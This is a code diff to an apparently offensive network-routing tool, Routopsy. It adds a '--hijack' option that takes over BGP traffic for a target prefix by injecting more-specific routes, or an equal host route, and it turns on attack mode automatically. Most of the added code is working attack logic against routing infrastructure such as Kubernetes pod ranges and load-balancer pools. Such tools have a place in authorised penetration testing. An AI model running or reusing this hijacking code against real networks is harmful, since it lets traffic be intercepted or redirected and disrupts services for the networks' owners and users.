@@ -461,6 +461,7 @@ if __name__== "__main__":
     parser.add_argument('--scan-timeout', required=False, type=int, default=None, help='Stop the scan after this many seconds even if --count packets have not arrived. Recommended for quiet protocols like BGP, e.g. --scan-timeout 20.')
     parser.add_argument('--attack-count', required=False, help='Specify the duration of a HSRP attack in number of packets to capture.', default=100)
     parser.add_argument('--inject', required=False, action='append', help='Specify an IP address to route. Example: 10.20.30.4/24 or 1.1.1.1/32',  nargs='+')
+    parser.add_argument('--hijack', required=False, action='append', nargs='+', help='BGP: hijack traffic for a target prefix by advertising its more-specific(s). For a block (e.g. a pod CIDR 10.244.0.0/16 or a LoadBalancer pool 192.0.2.0/24) Routopsy injects the covering more-specifics, which always win longest-prefix match. For a /32 host route it advertises the equal prefix (relies on BGP best-path). Implies --scan --attack.')
     # FIXME
     # fix the redirect flag description
     parser.add_argument('--redirect', required=False, action='append', help='Redirect this traffic to me', nargs='+')
@@ -513,7 +514,7 @@ if __name__== "__main__":
     redirect_local_ip_addresses = []
     inject_local_ip_addresses = []
 
-    if args.inject or args.redirect or args.redirect_local or args.inject_local:
+    if args.inject or args.redirect or args.redirect_local or args.inject_local or args.hijack:
         args.scan = True
         args.attack = True
 
@@ -550,6 +551,30 @@ if __name__== "__main__":
         if not valid_ips:
             validate = False
             print('IP addresses to be injected should be valid and in CIDR notation, eg. 10.20.30.3/24')
+
+    if args.hijack:
+        inject_ips = True
+        valid_ips = True
+
+        for target in args.hijack[0]:
+            if not utility.check_if_valid_ipaddress_with_cidr(target):
+                valid_ips = False
+                continue
+
+            more_specifics = bgp.compute_hijack_prefixes(target)
+            if bgp.is_host_route(target):
+                print('[hijack]{} is a host route; advertising the equal prefix {} '
+                      '(relies on BGP best-path, not longest-prefix-match).'.format(target, more_specifics[0]))
+            else:
+                print('[hijack]{} -> injecting more-specifics {} '
+                      '(longest-prefix-match always wins).'.format(target, ', '.join(more_specifics)))
+
+            for prefix in more_specifics:
+                inject_ip_addresses.append(prefix)
+
+        if not valid_ips:
+            validate = False
+            print('Hijack targets should be valid and in CIDR notation, eg. 203.0.113.0/24 or 192.0.2.1/32')
 
     if args.redirect:
         redirect_ips = True
